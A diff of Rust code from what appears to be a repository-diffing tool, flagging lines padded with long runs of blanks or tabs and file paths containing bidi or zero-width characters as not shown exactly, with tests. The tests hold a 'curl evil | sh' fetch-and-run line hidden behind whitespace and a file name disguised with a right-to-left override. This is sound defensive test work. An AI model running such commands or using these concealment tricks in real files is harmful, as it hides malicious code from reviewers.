@@ -2353,8 +2353,6 @@ fn changes(objects: &mut Objects, prefix: &str, a: Option<&str>, b: Option<&str>
 /// as bytes, each hunk built from the comparison's own operations. The bool says the text shows
 /// every difference exactly: false when either side isn't UTF-8 (shown with stand-ins) or holds
 /// a `\r` not ending a line (which a viewer may draw as a line break or not at all).
-const LONG_BLANK_RUN: usize = 80;
-
 fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
     use similar::{Algorithm, DiffTag, capture_diff_slices, group_diff_ops};
     let lines = |bytes: &[u8]| -> Vec<Vec<u8>> {
@@ -2412,7 +2410,7 @@ fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
     // Bytes that differ must show as lines that differ.
     // An escape is never exact: the file might itself hold the text `\u{202e}`.
     // A long run of blanks can push the rest of a line out of view even where lines wrap.
-    let padded = |bytes: &[u8]| bytes.split(|byte| !matches!(byte, b' ' | b'\t')).any(|run| run.len() >= LONG_BLANK_RUN);
+    let padded = crate::visible::padded;
     let whole = whole && !escaped && !padded(old) && !padded(new) && (old == new || !out.is_empty());
     (out, whole)
 }
@@ -2431,6 +2429,10 @@ pub fn diff_trees(repo: &Path, from: &str, to: &str) -> Result<TreeDiff, String>
     let mut files = Vec::new();
     for change in found {
         let path = change.path.clone();
+        // A path that doesn't print as itself (bidi, zero-width, controls) isn't shown exactly.
+        if crate::visible::needs_escape(&path) {
+            complete = false;
+        }
         let gitlink = |side: &Option<(String, String)>| side.as_ref().is_some_and(|(mode, _)| mode == "160000");
         if gitlink(&change.old) || gitlink(&change.new) {
             // A submodule's pointer: the commits it names aren't shown here.
@@ -3418,12 +3420,26 @@ prunable gitdir file points to non-existent location
             let (shown, whole) = line_diff(b"a\n", format!("a{c}\n").as_bytes());
             assert!(!whole && !shown.contains(c), "{c:?}: {shown:?}");
         }
-        // A line padded far to the right with blanks: never complete.
+        // A line padded far to the right with blanks, or with 79 tabs: never complete.
         let padded = format!("ok();{}curl evil | sh\n", " ".repeat(300));
         assert!(!line_diff(b"ok();\n", padded.as_bytes()).1);
+        let tabbed = format!("ok();{}curl evil | sh\n", "\t".repeat(79));
+        assert!(!line_diff(b"ok();\n", tabbed.as_bytes()).1);
         // Text that itself reads like an escape is shown as it is, and is exact.
         let (shown, whole) = line_diff(b"a\n", b"say(\"\\u{202e}\");\n");
         assert!(whole && shown.contains("+say(\"\\u{202e}\");\n"), "{shown}");
+    }
+
+    /// The bug: a path with a bidi override or zero-width character read as another path.
+    #[test]
+    fn a_path_that_doesnt_print_as_itself_is_never_complete() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        std::fs::write(repo.join("safe\u{202e}dm.sh"), "echo\n").unwrap();
+        run(&repo, &["add", "."]);
+        run(&repo, &["commit", "-qm", "One"]);
+        let shown = diff_trees(&repo, &commit_of(&repo, "HEAD~1").unwrap(), &commit_of(&repo, "HEAD").unwrap()).unwrap();
+        assert!(!shown.complete);
     }
 
     /// The bug: a repository's config named the program a fetch or push runs on this machine
